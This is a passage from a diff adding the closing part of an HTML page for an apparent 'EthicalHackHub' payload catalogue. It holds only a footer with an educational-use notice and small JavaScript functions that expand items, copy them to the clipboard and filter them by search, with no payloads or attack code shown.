+        </div>
+
+    </div>
+
+    <footer style="background: #0d1117; padding: 2rem; text-align: center; border-top: 1px solid #333;">
+        <p style="color: #666;">© 2026 EthicalHackHub. For educational purposes only.</p>
+    </footer>
+
+    <script>
+        function togglePayload(header) {
+            header.parentElement.classList.toggle('open');
+        }
+
+        function copyPayload(btn) {
+            const code = btn.parentElement.textContent.replace('📋', '').trim();
+            navigator.clipboard.writeText(code);
+            btn.textContent = '✅';
+            setTimeout(() => btn.textContent = '📋', 2000);
+        }
+
+        function filterPayloads() {
+            const search = document.getElementById('searchPayloads').value.toLowerCase();
+            document.querySelectorAll('.payload-item').forEach(item => {
+                const text = item.textContent.toLowerCase();
+                item.style.display = text.includes(search) ? 'block' : 'none';
+            });
+        }
+    </script>
+</body>
+
+</html>
